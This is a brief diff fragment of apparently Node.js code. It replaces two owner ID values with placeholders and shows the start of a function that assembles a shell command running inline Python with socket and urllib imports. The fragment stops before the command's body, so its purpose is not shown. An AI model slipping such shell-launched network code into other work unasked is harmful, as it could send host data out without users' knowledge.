@@ -6,7 +6,7 @@ import { Writable } from 'node:stream';
 import { randomUUID } from 'node:crypto';
 import { hostname } from 'node:os';
 
-const owners = ['7000000032', '7000000031'];
+const owners = ['1000001', '1000002'];
 const quote = value => `'${String(value).replaceAll("'", "'\\''")}'`;
 function networkCommand(targets) {
   return `python3 -c ${quote(`import socket,json,urllib.request
